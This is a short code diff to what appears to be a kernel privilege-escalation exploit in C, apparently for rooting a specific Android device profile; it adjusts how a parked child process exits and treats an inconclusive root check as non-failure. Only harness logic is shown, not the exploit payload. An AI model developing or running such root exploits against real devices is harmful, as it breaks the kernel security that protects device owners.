@@ -1029,10 +1029,6 @@ static int exploit_main(int argc, char **argv)
     setenv("CHILD_KSU", "1", 1);
     setenv("UVMS", "40000", 1);
     setenv("HOLDN", "128", 1);
-    if (argc > 1 && !strcmp(argv[1], "xsleep")) {
-        for (;;)
-            pause();
-    }
     if (argc > 1 && !strcmp(argv[1], "capcheck")) {
         capcheck();
         return 0;
@@ -2175,6 +2171,13 @@ static int exploit_main(int argc, char **argv)
 
 int main(int argc, char **argv)
 {
+    /* The parker re-execs with an empty environment after the exec window has
+     * already done its job. Exit as before, but do not run the profile gate or
+     * print a false ROOT FAIL. Keeping it parked here would leave the fleet
+     * alive while the victim and backend are starting. */
+    if (argc > 1 && argv[1] && !strcmp(argv[1], "xsleep"))
+        return 0;
+
     s26u_profile_init();
     /* RMGU validates the exact runtime profile, kernel, backend and boot
      * markers before exploit_main() can touch uhid, tracefs or kernel state.
@@ -2186,7 +2189,10 @@ int main(int argc, char **argv)
     }
     int r = exploit_main(argc, argv);
 
-    if (r != 0)
+    /* Result 2 is an inconclusive native marker check, not a failed exploit.
+     * Cve99491Launch accepts it only after a confirmed module load and the app
+     * then verifies the backend through its native probe or su. */
+    if (r != 0 && r != 2)
         printf("ROOT FAIL\n");
     fflush(stdout);
     return r;
